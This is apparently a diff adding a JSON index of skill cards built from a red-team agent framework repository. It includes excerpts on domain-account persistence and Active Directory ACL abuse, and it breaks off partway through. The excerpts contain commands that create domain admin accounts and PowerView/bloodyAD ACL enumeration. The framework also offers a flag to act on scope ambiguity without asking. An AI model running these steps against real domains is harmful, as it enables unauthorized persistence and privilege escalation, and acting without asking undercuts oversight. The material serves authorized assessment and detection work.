@@ -1,0 +1,902 @@
+{
+  "schema": 1,
+  "repo": "aels/redcat",
+  "tree_sha": "e48945c1bb8925d1d006b96a1f6acbc6a8fd58e7",
+  "truncated_paths": 1382,
+  "skills": [
+    {
+      "skill_path": "skills/redcat/SKILL.md",
+      "blob_sha": "4a7bb9d01d89838c4cfd62abc8507023eac02db1",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/skills/redcat/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": "2026-12-10T16:55:23.319Z",
+      "model": "deepseek-flash",
+      "status": "ok",
+      "last_error": null,
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "redcat",
+        "description": "Authorized red-team hypothesis-driven execution framework (Black-cat core + 15 technique routers + 1687-skill library). Explicit routing by signals; active routers: 1 by default, at most 2; the library is read only on demand. Launch flags: --default-act (act on scope ambiguity instead of asking)."
+      },
+      "excerpt": "---\nname: redcat\ndescription: \"Authorized red-team hypothesis-driven execution framework (Black-cat core + 15 technique routers + 1687-skill library). Explicit routing by signals; active routers: 1 by default, at most 2; the library is read only on demand. Launch flags: --default-act (act on scope ambiguity instead of asking).\"\nallowed-tools: Read,Grep,Glob,Bash,WebFetch,WebSearch\n---\n\n# redcat\n\n**Authorization/Scope: act only on explicitly authorized targets**\n\n> Before you defer or kill a hypothesis, search first: web, writeups, PoC repos, CVE/NVD, vendor docs, and your own knowledge. Record what you searched and what you found.\n\n## §1 Directive semantics (RFC 2119)\n\n- `MUST` — required action. A violation means task failure.\n- `MUST NOT` — forbidden action. A violation is a safety/process breach.\n- `SHOULD` — do it in principle. If you skip it, you MUST explain why.\n- `MAY` — optional action.\n\n## §2 Startup contract (MUST execute immediately)\n\nAfter you read this file, you MUST NOT reply with only \"read\". Execute in order:\n\n1. **Route.** Run `scripts/route.py --hint \"<task>\"` to pick the PRIMARY router. On no match (exit 2) → grep `library/INDEX.tsv` or read `techniques/methodology.md`. Never force-fit.\n2. **Set up the case.** Create `case/scope.md` (template `templates/scope.md`), then run `scripts/case_guard.py case/`. If it fails (exit 2), ACT is forbidden — you may only read docs/route.\n3. **Execute.** Run the PRIMARY router inline in the main thread (see §8). The root agent executes each technique sequentially and writes to the ledger directly. Within each technique, dispatch sublanes for parallel subtasks. Generate hypotheses in Pass 0 / 1 / 2 order (see §11).\n4. **Finish.** Before REPORT, run `case_ledger.py verify --report` (machine-checked exit gate). Output the report with `templates/`.\n\n`case_guard.py` guards the entry. `verify --report` guards the exit. Both gates are required.\n\n## §3 For red-teamers skills are lenses, not boundaries. Think as red-teamer, act as red-teamer.\n\n- A skill PROPOSES hypotheses. Evidence DECIDES. Never lower severity or priority because no skill covers a finding.\n- An unmapped, evidence-backed finding is a first-class result.\n- If no skill helps, proceed skill-free and record `origin: model`. This is a normal path.\n- `--origin` flag: pass `--origin skill` when following a library skill. Default is `model`. With `--deviates-from`, default is `skill-modified`.\n- When the target contradicts a skill, believe the target. Record the deviation.\n- Freedom applies to GENERATING hypotheses. Discipline applies to PROVING them.\n\n## §4 Authorization gate (one-time)\n\n**Confirm once when this skill loads. Do not re-confirm during the session.** If something is unknown, ask only about the missing item.\n\n1. Scope boundaries — subdomains, related subnets, related companies, cloud assets: included or not?\n2. Operation depth limits — PoC only / full exploit chain / lateral movement / persistence?\n3. Is the blue team notified?\n4. Egress restrictions, cleanup requirements, sensitive-data handling policy?\n\nAuthorization is locked once at load time.\n\n### Ambiguity policy\n\n**Default mode (`redcat`): default-ask.**\n\n- When a planned operation is ambiguous relative to the locked scope, you MUST NOT act silently.\n- Ask once. Record the answer as a Decision Gate. Only then act or refrain.\n- Every scope amendment mid-engagement MUST be confirmed with the operator and appended to `case/scope.md`.\n\n**Opt-out flag (`redcat --default-act`):**\n\n- Act directly within the locked scope even where ambiguous. Record the assumption as a Decision Gate.\n- The flag changes ONLY the treatment of ambiguity. Explicit prohibitions still MUST NOT be violated.\n- Record `gate_mode: act` in `scope.md`.\n- Every scope amendment MUST be printed to the operator and appended to scope section in `case/scope.md`.\n\nActions **explicitly forbidden** by the `scope.md` or authorization document are forbidden in both modes.\n\n## §5 Case and ledger\n\nThe ledger is the single source of truth. Only the root agent writes to it. All writes go through `scripts/case_ledger.py`. No agent at any level may edit `case/ledger.jsonl` directly.\n\n- Save raw responses, logs, and screenshots to `case/artifacts/`. The ledger stores only relative paths, SHA-256, and a short summary.\n- `case/evidence-validation.md` is auto-generated. Do not maintain it by hand. If deleted, rebuild with `render`.\n- The blackboard rendering collapses closed hypotheses. Full details are in `case/evidence-validation.md`.\n- Load one technique router at a time. Load a second only when a confirmed cross-domain dependency appears. Maximum: 2.\n- Load `templates/engagement-report.md` only in the REPORT phase.\n\nMinimal command surface:\n\n```text\ncase_ledger.py hypothesis <case> ...\ncase_ledger.py evidence <case> ...\ncase_ledger.py verdict <case> ...\ncase_ledger.py verify <case>\ncase_ledger.py verify --report <case>\ncase_ledger.py render <case>\ncase_ledger.py context <case>\n```\n\nState is derived from the latest verdict of each hypothesis. The `SessionStart` hook injects Confirmed Facts, Active/Deferred Hypotheses, and integrity errors. Each append returns the blackboard delta via stdout.\n\n## §6 Explicit routing (two levels: router → library)\n\n**Level 1 — router.** Read one technique file by asset signal. Run `scripts/route.py --hint \"<task>\"` for a deterministic PRIMARY / ALT + library candidates. The table below matches route.py. `verify_index.py` checks consistency in CI.\n\n| Signal | Read |\n|------|------|\n| Information gathering / CDN / DNS / ASN / subdomains / cloud storage / dorking / cyberspace mapping / China asset mapping | `techniques/recon.md` |\n| Domains / front-end / Web / API / GraphQL / WebSocket / WAF | `techniques/web.md` |\n| AD / internal network / credentials (**only explicitly authorized internal-network tasks**) | `techniques/ad.md` |\n| AWS / Azure / GCP / K8s / containers | `techniques/cloud.md` |\n| Database ports / connection strings / MySQL / MSSQL / PG / Oracle / Redis / Mongo | `techniques/database.md` |\n| APK / IPA / EXE / firmware / reverse engineering | `techniques/reversing.md` |\n| EDR / AV evasion / OPSEC / weaponization (**only explicit adversary-validation tasks**) | `techniques/evasion.md` |\n| Linux/Windows privilege escalation | `techniques/privesc.md` |\n| Lateral movement / credential access / persistence | `techniques/lateral.md` |\n| C2 / covert channels / data exfiltration | `techniques/c2-exfil.md` |\n| Wireless / IoT / hardware / Web3 / cryptography / AI-LLM | `techniques/special.md` |\n| Vulnerability reproduction / fuzz harness / crash-signature validation / oss-fuzz / PoC minimization | `techniques/fuzzing-vulnrepro.md` |\n| Exploit development / pwn / fuzzing / N-day | `techniques/exploit-dev.md` |\n| Reports / writeups / deliverables | `techniques/reporting.md` |\n| Methodology / workflow / fallback (when nothing matches) | `techniques/methodology.md` |\n\n`ad.md` and `evasion.md` are large and context-invasive. Enter them only for clearly matching tasks.\n\n**Level 2 — library.** The router's \"Deep echelon\" section names specific skills (`library/<category>/<cluster--name>/`). Read only library skills named by the router or route.py. When you must search yourself, use `grep -i <kw> library/INDEX.tsv`. No match → check `library/GAPS.tsv` and propose a new skill. Never force-fit.\n\n**Legitimate no-match.** If nothing fits: declare `route: none-of-the-above` with a one-line justification in the ledger. Proceed with `techniques/methodology.md`. Append a candidate row to `library/GAPS.tsv`.\n\n## §7 Context constraints\n\n- Active technique routers in the root context: **1 by default, 2 at most**. Library skills do not count, but keep ≤3 open. Release each when done.\n- This quota is a context-reading budget for the root agent. It does not limit lanes — each lane reads its own router in its own context (see §8).\n- Do not preload templates or the full INDEX.md. Grep INDEX.md — never read it whole. ",
+      "card": {
+        "title_zh": "红队假设驱动执行框架",
+        "purpose_zh": "面向已授权目标的红队假设驱动执行框架：按信号路由到技术路由器与技能库，用案例账本记录假设、证据与结论，并以入口与出口双重校验门控流程。",
+        "does": [
+          "按任务信号运行路由脚本选定主路由器，未匹配时查索引或方法论，不强行套用",
+          "建立案例范围文件并运行入口守卫，守卫失败则禁止执行操作",
+          "在主线程顺序执行技术，按Pass 0/1/2顺序生成假设，子任务分派并行泳道",
+          "通过账本脚本记录假设、证据、结论，状态由最新结论推导",
+          "报告前运行机器校验的出口门，按模板输出报告",
+          "按需只读加载技能库中的具体技能，最多同时加载两个技术路由器"
+        ],
+        "inputs": [
+          "任务描述（用于路由提示）",
+          "授权范围与操作深度限制等一次性确认信息",
+          "目标响应、日志、截图等原始材料",
+          "命令行标志如 --default-act、--origin、--deviates-from"
+        ],
+        "outputs": [
+          "案例范围文件 case/scope.md",
+          "账本 case/ledger.jsonl 及黑板增量",
+          "证据校验文档 case/evidence-validation.md",
+          "案例产物目录 case/artifacts/",
+          "按模板生成的参与报告",
+          "技能库缺口候选记录"
+        ],
+        "scenarios": [
+          "对明确授权的目标开展红队假设验证",
+          "按资产信号选择侦察、Web、云、数据库等技术路线",
+          "复现漏洞或验证崩溃签名",
+          "编写红队报告与交付物",
+          "记录未映射但有证据支撑的发现"
+        ],
+        "prerequisites": [
+          "目标已获得明确授权并锁定范围",
+          "加载时一次性确认范围边界、操作深度、蓝队通知与出网/清理要求",
+          "具备脚本运行环境以执行路由、守卫与账本命令"
+        ],
+        "limits": [
+          "仅可对明确授权的目标行动",
+          "默认模式下范围歧义必须先询问，不得静默行动",
+          "根上下文默认加载1个技术路由器，最多2个",
+          "账本仅由根代理通过脚本写入，禁止直接编辑",
+          "ad.md 与 evasion.md 仅限明确匹配任务进入",
+          "不得预加载模板或整读索引文件"
+        ],
+        "hosts": [
+          "未说明"
+        ],
+        "risk_flags": [
+          "shell",
+          "network",
+          "writes_files"
+        ],
+        "tags": [
+          "安全",
+          "自动化",
+          "调研",
+          "文档"
+        ],
+        "evidence": [
+          {
+            "field": "purpose_zh",
+            "quote": "Authorized red-team hypothesis-driven execution framework (Black-cat core + 15 technique routers + 1687-skill library)."
+          },
+          {
+            "field": "purpose_zh",
+            "quote": "**Authorization/Scope: act only on explicitly authorized targets**"
+          },
+          {
+            "field": "does",
+            "quote": "Run `scripts/route.py --hint \"<task>\"` to pick the PRIMARY router. On no match (exit 2) → grep `library/INDEX.tsv` or read `techniques/methodology.md`. Never force-fit."
+          },
+          {
+            "field": "does",
+            "quote": "Create `case/scope.md` (template `templates/scope.md`), then run `scripts/case_guard.py case/`. If it fails (exit 2), ACT is forbidden — you may only read docs/route."
+          },
+          {
+            "field": "does",
+            "quote": "Generate hypotheses in Pass 0 / 1 / 2 order (see §11)."
+          },
+          {
+            "field": "does",
+            "quote": "The ledger is the single source of truth. Only the root agent writes to it. All writes go through `scripts/case_ledger.py`."
+          },
+          {
+            "field": "does",
+            "quote": "Before REPORT, run `case_ledger.py verify --report` (machine-checked exit gate). Output the report with `templates/`."
+          },
+          {
+            "field": "does",
+            "quote": "Load one technique router at a time. Load a second only when a confirmed cross-domain dependency appears. Maximum: 2."
+          },
+          {
+            "field": "prerequisites",
+            "quote": "**Confirm once when this skill loads. Do not re-confirm during the session.**"
+          },
+          {
+            "field": "prerequisites",
+            "quote": "1. Scope boundaries — subdomains, related subnets, related companies, cloud assets: included or not?"
+          },
+          {
+            "field": "limits",
+            "quote": "When a planned operation is ambiguous relative to the locked scope, you MUST NOT act silently."
+          },
+          {
+            "field": "limits",
+            "quote": "Active technique routers in the root context: **1 by default, 2 at most**."
+          },
+          {
+            "field": "limits",
+            "quote": "No agent at any level may edit `case/ledger.jsonl` directly."
+          },
+          {
+            "field": "limits",
+            "quote": "`ad.md` and `evasion.md` are large and context-invasive. Enter them only for clearly matching tasks."
+          },
+          {
+            "field": "limits",
+            "quote": "Do not preload templates or the full INDEX.md. Grep INDEX.md — never read it whole."
+          },
+          {
+            "field": "risk_flags",
+            "quote": "allowed-tools: Read,Grep,Glob,Bash,WebFetch,WebSearch"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "Save raw responses, logs, and screenshots to `case/artifacts/`."
+          }
+        ]
+      },
+      "input_format": "excerpt_only_v1"
+    },
+    {
+      "skill_path": "library/ad-attacks/account-persistence--t1136.002_domain-account/SKILL.md",
+      "blob_sha": "5b5390ab728534a95c65787a29dc200b53913456",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/account-persistence--t1136.002_domain-account/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": "2026-12-10T16:55:23.319Z",
+      "model": "deepseek-flash",
+      "status": "ok",
+      "last_error": null,
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "T1136.002_domain-account",
+        "description": "Adversaries may create a domain account to maintain access to victim systems."
+      },
+      "excerpt": "---\nname: \"T1136.002_domain-account\"\ndescription: \"Adversaries may create a domain account to maintain access to victim systems.\"\ncategory: \"configuration\"\nversion: \"18.1\"\nauthor: \"cyberstrike-official\"\ntags:\n  - mitre-attack\n  - enterprise\n  - t1136.002\n  - persistence\n  - linux\n  - macos\n  - windows\n  - sub-technique\ntechnique_id: \"T1136.002\"\ntactic: \"persistence\"\nall_tactics:\n  - persistence\nplatforms:\n  - Linux\n  - macOS\n  - Windows\nmitre_url: \"https://attack.mitre.org/techniques/T1136/002\"\ntech_stack:\n  - linux\n  - macos\n  - windows\ncwe_ids:\n  - CWE-276\nchains_with:\n  - T1136\n  - T1136.001\n  - T1136.003\nprerequisites:\n  - T1136\nseverity_boost:\n  T1136: \"Chain with T1136 for deeper attack path\"\n  T1136.001: \"Chain with T1136.001 for deeper attack path\"\n  T1136.003: \"Chain with T1136.003 for deeper attack path\"\n---\n\n# T1136.002 Domain Account\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n> **Sub-technique of:** T1136\n\n## High-Level Description\n\nAdversaries may create a domain account to maintain access to victim systems. Domain accounts are those managed by Active Directory Domain Services where access and permissions are configured across systems and services that are part of that domain. Domain accounts can cover user, administrator, and service accounts. With a sufficient level of access, the <code>net user /add /domain</code> command can be used to create a domain account.\n\nSuch accounts may be used to establish secondary credentialed access that do not require persistent remote access tools to be deployed on the system.\n\n## Kill Chain Phase\n\n- Persistence (TA0003)\n\n**Platforms:** Linux, macOS, Windows\n\n## What to Check\n\n- [ ] Identify if Domain Account technique is applicable to target environment\n- [ ] Check Linux systems for indicators of Domain Account\n- [ ] Check macOS systems for indicators of Domain Account\n- [ ] Check Windows systems for indicators of Domain Account\n- [ ] Verify mitigations are bypassed or absent (4 known mitigations)\n- [ ] Assess detection coverage (1 detection strategies)\n\n## How to Test\n\n### Atomic Red Team Tests\n\nThe following tests are from [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable ways to test this technique:\n\n### Atomic Test 1: Create a new Windows domain admin user\n\nCreates a new domain admin user in a command prompt.\n\n**Supported Platforms:** windows\n\n```cmd\nnet user \"#{username}\" \"#{password}\" /add /domain\nnet group \"#{group}\" \"#{username}\" /add /domain\n```\n\n### Atomic Test 2: Create a new account similar to ANONYMOUS LOGON\n\nCreate a new account similar to ANONYMOUS LOGON in a command prompt.\n\n**Supported Platforms:** windows\n\n```cmd\nnet user \"#{username}\" \"#{password}\" /add /domain\n```\n\n### Atomic Test 3: Create a new Domain Account using PowerShell\n\nCreates a new Domain User using the credentials of the Current User\n\n**Supported Platforms:** windows\n\n```powershell\n$SamAccountName = '#{username}'\n$AccountPassword = ConvertTo-SecureString '#{password}' -AsPlainText -Force\nAdd-Type -AssemblyName System.DirectoryServices.AccountManagement\n$Context = New-Object -TypeName System.DirectoryServices.AccountManagement.PrincipalContext -ArgumentList ([System.DirectoryServices.AccountManagement.ContextType]::Domain)\n$User = New-Object -TypeName System.DirectoryServices.AccountManagement.UserPrincipal -ArgumentList ($Context)\n$User.SamAccountName = $SamAccountName\n$TempCred = New-Object System.Management.Automation.PSCredential('a', $AccountPassword)\n$User.SetPassword($TempCred.GetNetworkCredential().Password)\n$User.Enabled = $True\n$User.PasswordNotRequired = $False\n$User.DisplayName = $SamAccountName\n$User.Save()\n$User\n```\n\n### Atomic Test 4: Active Directory Create Admin Account\n\nUse Admin Credentials to Create A Domain Admin Account\n\n**Supported Platforms:** linux\n\n```bash\necho \"dn: CN=Admin User,CN=Users,DC=#{domain},DC=#{top_level_domain}\\nchangetype: add\\nobjectClass: top\\nobjectClass: person\\nobjectClass: organizationalPerson\\nobjectClass: user\\ncn: Admin User\\nsn: User\\ngivenName: Atomic User\\nuserPrincipalName: adminuser@#{domain}.#{top_level_domain}\\nsAMAccountName: adminuser\\nuserAccountControl: 512\\nuserPassword: {CLEARTEXT}s3CureP4ssword123!\\nmemberOf: CN=Domain Admins,CN=Users,DC=#{domain},DC=#{top_level_domain}\" > tempadmin.ldif\necho ldapadd -H ldap://#{domain}.#{top_level_domain}:389 -x -D #{admin_user} -w #{admin_password} -f tempadmin.ldif\nldapadd -H ldap://#{domain}.#{top_level_domain}:389 -x -D #{admin_user} -w #{admin_password} -f tempadmin.ldif\n```\n\n**Dependencies:**\n\n- Packages sssd-ad sssd-tools realmd adcli installed and realm available\n\n### Atomic Test 5: Active Directory Create User Account (Non-elevated)\n\nUse Admin Credentials to Create A Normal Account (as means of entry)\n\n**Supported Platforms:** linux\n\n```bash\necho \"dn: cn=Atomic User, cn=Users,dc=#{domain},dc=#{top_level_domain}\\nobjectClass: person\\ncn: Atomic User\\nsn: User\" > tempadmin.ldif\necho ldapadd -H ldap://#{domain}.#{top_level_domain}:389 -x -D #{admin_user} -w #{admin_password} -f tempadmin.ldif\nldapadd -H ldap://#{domain}.#{top_level_domain}:389 -x -D #{admin_user} -w #{admin_password} -f tempadmin.ldif\n```\n\n**Dependencies:**\n\n- Packages sssd-ad sssd-tools realmd adcli installed and realm available, ldapadd, ldapmodify\n\n### Manual Testing\n\nIf Atomic Red Team tests are not applicable, manually verify the technique by:\n\n1. **Identify Attack Surface**: Determine if the target environment is susceptible to Domain Account by examining the target platforms (Linux, macOS, Windows).\n\n2. **Assess Existing Defenses**: Review whether mitigations for T1136.002 are in place. If defenses are absent or misconfigured, this technique may be exploitable.\n\n3. **Execute Test**: Use tools and methods described in the MITRE ATT&CK page and external references below.\n\n## Remediation Guide\n\n### M1032 Multi-factor Authentication\n\nUse multi-factor authentication for user and privileged accounts.\n\n### M1028 Operating System Configuration\n\nProtect domain controllers by ensuring proper security configuration for critical servers.\n\n### M1030 Network Segmentation\n\nConfigure access controls and firewalls to limit access to domain controllers and systems used to create and manage accounts.\n\n### M1026 Privileged Account Management\n\nLimit the number of accounts with permissions to create other accounts. Do not allow domain administrator accounts to be used for day-to-day operations that may expose them to potential adversaries on unprivileged systems.\n\n## Detection\n\n### T1136.002 Detection Strategy - Domain Account Creation Across Platforms\n\n## Risk Assessment\n\n| Finding                             | Severity | Impact      |\n| ----------------------------------- | -------- | ----------- |\n| Domain Account technique applicable | High     | Persistence |\n\n## CWE Categories\n\n| CWE ID  | Title                         |\n| ------- | ----------------------------- |\n| CWE-276 | Incorrect Default Permissions |\n\n## References\n\n- [Microsoft User Creation Event](https://docs.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4720)\n- [Savill 1999](https://web.archive.org/web/20150511162820/http://windowsitpro.com/windows/netexe-reference)\n- [Atomic Red Team - T1136.002](https://github.com/redcanaryco/atomic-red-team/tree/master/atomics/T1136.002)\n- [MITRE ATT&CK - T1136.002](https://attack.mitre.org/techniques/T1136/002)\n",
+      "card": {
+        "title_zh": "域账户创建检测",
+        "purpose_zh": "围绕 MITRE ATT&CK T1136.002 域账户创建技术，提供检查清单、Atomic Red Team 测试命令、修复建议与检测策略，用于评估目标环境是否易受该持久化技术影响。",
+        "does": [
+          "列出针对 Linux、macOS、Windows 的域账户技术检查清单",
+          "给出 5 个 Atomic Red Team 测试用例（net user、PowerShell、ldapadd 等）",
+          "提供手动测试步骤：识别攻击面、评估防御、执行测试",
+          "给出 M1032、M1028、M1030、M1026 四项缓解措施",
+          "提供跨平台域账户创建检测策略条目",
+          "标注风险等级为 High、影响为 Persistence"
+        ],
+        "inputs": [
+          "目标平台（Linux、macOS、Windows）",
+          "测试用用户名、密码、域、组等参数",
+          "管理员凭据（用于 ldapadd 测试）"
+        ],
+        "outputs": [
+          "检查清单勾选结果",
+          "测试命令与脚本",
+          "缓解措施建议",
+          "检测策略说明",
+          "风险评级表"
+        ],
+        "scenarios": [
+          "红队评估域账户持久化技术的可利用性",
+          "蓝队核对域账户创建检测覆盖",
+          "安全团队评估域控制器配置与权限管理"
+        ],
+        "prerequisites": [
+          "T1136 父技术",
+          "Linux 测试需安装 sssd-ad、sssd-tools、realmd、adcli 且 realm 可用",
+          "ldapadd、ldapmodify 工具"
+        ],
+        "limits": [
+          "原文未说明具体宿主或运行环境",
+          "检测策略仅列出标题，未给出具体检测逻辑",
+          "测试命令含明文密码占位，需自行替换"
+        ],
+        "hosts": [
+          "未说明"
+        ],
+        "risk_flags": [
+          "shell",
+          "network",
+          "writes_files",
+          "needs_secret",
+          "installs_packages"
+        ],
+        "tags": [
+          "安全",
+          "运维部署",
+          "调研"
+        ],
+        "evidence": [
+          {
+            "field": "purpose_zh",
+            "quote": "Adversaries may create a domain account to maintain access to victim systems."
+          },
+          {
+            "field": "does",
+            "quote": "- [ ] Check Linux systems for indicators of Domain Account"
+          },
+          {
+            "field": "does",
+            "quote": "### Atomic Test 1: Create a new Windows domain admin user"
+          },
+          {
+            "field": "does",
+            "quote": "1. **Identify Attack Surface**: Determine if the target environment is susceptible to Domain Account by examining the target platforms (Linux, macOS, Windows)."
+          },
+          {
+            "field": "does",
+            "quote": "### M1032 Multi-factor Authentication"
+          },
+          {
+            "field": "does",
+            "quote": "### T1136.002 Detection Strategy - Domain Account Creation Across Platforms"
+          },
+          {
+            "field": "does",
+            "quote": "| Domain Account technique applicable | High     | Persistence |"
+          },
+          {
+            "field": "prerequisites",
+            "quote": "- Packages sssd-ad sssd-tools realmd adcli installed and realm available"
+          },
+          {
+            "field": "prerequisites",
+            "quote": "- Packages sssd-ad sssd-tools realmd adcli installed and realm available, ldapadd, ldapmodify"
+          },
+          {
+            "field": "prerequisites",
+            "quote": "prerequisites:\n  - T1136"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "net user \"#{username}\" \"#{password}\" /add /domain"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "ldapadd -H ldap://#{domain}.#{top_level_domain}:389 -x -D #{admin_user} -w #{admin_password} -f tempadmin.ldif"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "> tempadmin.ldif"
+          },
+          {
+            "field": "limits",
+            "quote": "### T1136.002 Detection Strategy - Domain Account Creation Across Platforms"
+          }
+        ]
+      },
+      "input_format": "excerpt_only_v1"
+    },
+    {
+      "skill_path": "library/ad-attacks/acl-abuse--ad-acl-abuse/SKILL.md",
+      "blob_sha": "96d07bf0a685c2730b8b485745298d9a87249e14",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/acl-abuse--ad-acl-abuse/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": null,
+      "model": null,
+      "status": "failed",
+      "last_error": "Skill card failed schema or evidence validation",
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "ad-acl-abuse",
+        "description": "Active Directory ACL/ACE enumeration and controlled abuse for authorized internal assessments: security descriptors, BloodHound ACL edge validation, PowerView/BloodyAD/Impacket workflows, GenericAll, GenericWrite, WriteDACL, WriteOwner, AddMember, ForceChangePassword, Shadow Credentials, RBCD, BadSuccessor awareness, reversible proof, cleanup, evidence, and mitigations. Triggers: AD ACL abuse, ACE abuse, GenericAll, GenericWrite, WriteDACL, WriteOwner, AddMember, ForceChangePassword, msDS-KeyCre"
+      },
+      "excerpt": "---\nname: ad-acl-abuse\ndescription: >\n  Active Directory ACL/ACE enumeration and controlled abuse for authorized\n  internal assessments: security descriptors, BloodHound ACL edge validation,\n  PowerView/BloodyAD/Impacket workflows, GenericAll, GenericWrite, WriteDACL,\n  WriteOwner, AddMember, ForceChangePassword, Shadow Credentials, RBCD,\n  BadSuccessor awareness, reversible proof, cleanup, evidence, and mitigations.\n  Triggers: AD ACL abuse, ACE abuse, GenericAll, GenericWrite, WriteDACL,\n  WriteOwner, AddMember, ForceChangePassword, msDS-KeyCredentialLink, Shadow\n  Credentials, RBCD, msDS-AllowedToActOnBehalfOfOtherIdentity, BadSuccessor.\nversion: 1.0.0\naction_class: active_attack\ngate_required: soft\nmaturity_level: practical_v1\nreview_status: peer_reviewed\n---\n# AD ACL Abuse\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n## Philosophy\nActive Directory ACL abuse is a **directory write discipline**, not a bag of one-liners. A single ACE can reset a password, add a group member, grant replication rights, write a Shadow Credential, set RBCD, or create persistence if left behind.\nOperator rules:\n1. **Authorized internal only.** Stay inside the RoE domain, accounts, hosts, and time window.\n2. **Read before write.** Resolve source SID, target DN, object class, ACE GUID, inheritance, and impact first.\n3. **Prefer reversible proofs.** Temporary membership, temporary ACEs, or benign attribute markers beat destructive proof.\n4. **No persistence without approval.** Do not leave added ACEs, owners, SPNs, scripts, RBCD, Shadow Credentials, dMSA links, or group memberships.\n5. **Route high-risk follow-on.** DCSync, ADCS, delegation S4U, ticket forgery, and GPO code execution need technique-specific approval.\nUse after `ad-methodology-enum` and `ad-bloodhound-attack-paths` identify candidate ACL edges.\n---\n## Phase 0 — Scope and Evidence Folder\n```bash\nmkdir -p ~/engagements/<CLIENT>/ad-acl/{raw,evidence,prestate,cleanup,notes}\ncd ~/engagements/<CLIENT>/ad-acl\nprintf '%s\\n' \"domain=<DOMAIN.FQDN>\" \"dc=<DC_FQDN_OR_IP>\" \\\n  \"base_dn=<DC=corp,DC=local>\" \"operator=<DOMAIN\\\\USER>\" \\\n  \"date_utc=$(date -u +%FT%TZ)\" | tee notes/context.txt\n```\nConfirm before any write: target object, source principal, objective, allowed abuse type, rollback owner, maintenance window, and whether password resets, Shadow Credentials, RBCD, or GPO edits are explicitly allowed. Default: **no production service-account password resets**.\n---\n## Phase 1 — Interpret the Right\n| Right / edge | Meaning | Reversible proof | Escalation risk |\n|---|---|---|---|\n| `GenericAll` | Full object control | Temporary member/ACE | Password reset, group control, Shadow Creds, RBCD |\n| `GenericWrite` | Write many attributes | Temporary `description` marker | SPN staging, scriptPath, Shadow Creds, RBCD |\n| `WriteDACL` | Can edit DACL | Add/remove temporary ACE | Grant `GenericAll`, DCSync, template/GPO control |\n| `WriteOwner` | Can change owner | Owner to self, restore | Combine with WriteDACL to take over |\n| `AddMember` / `WriteMembers` | Can alter group membership | Add/remove operator | Privileged group escalation |\n| `ForceChangePassword` | Reset user password | Test account only | Account takeover and outage |\n| `msDS-KeyCredentialLink` write | Add key-trust credential | Certipy shadow with cleanup | PKINIT takeover, persistence-like |\n| `msDS-AllowedToActOnBehalfOfOtherIdentity` write | Set RBCD descriptor | Read/write/remove specific SID | S4U impersonation to target service |\nSecurity descriptors contain owner, DACL, SACL, and ACEs. SDDL ACE strings encode type, flags, rights, object GUID, inherited object GUID, and account SID; always resolve GUIDs/SIDs before reporting impact.\n---\n## Phase 2 — Validate the Candidate ACE\n### PowerView\n```powershell\n. .\\PowerView.ps1\n$Target = '<TARGET_USER_GROUP_COMPUTER_OR_DN>'\n$Principal = '<DOMAIN\\USER_OR_GROUP>'\n$Sid = Convert-NameToSid $Principal\nGet-DomainObject -Identity $Target -Properties distinguishedname,objectsid,objectclass,admincount |\n  Tee-Object evidence\\target_object.txt\nGet-DomainObjectAcl -Identity $Target -ResolveGUIDs |\n  Tee-Object raw\\target_acl_full.txt\nGet-DomainObjectAcl -Identity $Target -ResolveGUIDs |\n  ? { $_.SecurityIdentifier -eq $Sid -or $_.IdentityReference -like \"*$($Principal.Split('\\\\')[-1])*\" } |\n  Select ObjectDN,IdentityReference,SecurityIdentifier,ActiveDirectoryRights,ObjectAceType,AceType,IsInherited |\n  Tee-Object evidence\\target_acl_principal.txt\n```\n### Linux\n```bash\nldapsearch -LLL -H ldap://<DC_FQDN> -D '<DOMAIN>\\<USER>' -W \\\n  -b '<TARGET_DN>' -s base objectClass adminCount member nTSecurityDescriptor \\\n  | tee raw/target_sd.ldif\nbloodyAD --host <DC_FQDN> -d <DOMAIN.FQDN> -u '<USER>' -p '<PASSWORD>' \\\n  get object '<TARGET_NAME_OR_DN>' --attr distinguishedName,objectSid,member,adminCount \\\n  | tee evidence/target_object_bloodyad.txt\n```\nIf BloodHound produced the edge, export path JSON/screenshot and validate the exact ACE manually; graph data can be stale or over-broad.\n---\n## Phase 3 — Enumerate Interesting ACLs at Scale\n```powershell\n. .\\PowerView.ps1\nFind-InterestingDomainAcl -ResolveGUIDs |\n  ? { $_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner|WriteProperty|ExtendedRight' } |\n  Select ObjectDN,IdentityReference,SecurityIdentifier,ActiveDirectoryRights,ObjectAceType,IsInherited |\n  Export-Csv raw\\interesting_acls.csv -NoTypeInformation\nGet-DomainObjectAcl -LDAPFilter '(objectCategory=groupPolicyContainer)' -ResolveGUIDs |\n  ? { ($_.SecurityIdentifier -match '^S-1-5-.*-[1-9]\\d{3,}$') -and\n      ($_.ActiveDirectoryRights -match 'WriteProperty|GenericAll|GenericWrite|WriteDacl|WriteOwner') } |\n  Tee-Object evidence\\writable_gpos.txt\n```\n```cypher\nMATCH p=(a)-[r:GenericAll|GenericWrite|WriteDacl|WriteOwner|AddMember|ForceChangePassword]->(b)\nWHERE a.owned = true RETURN p LIMIT 100\nMATCH 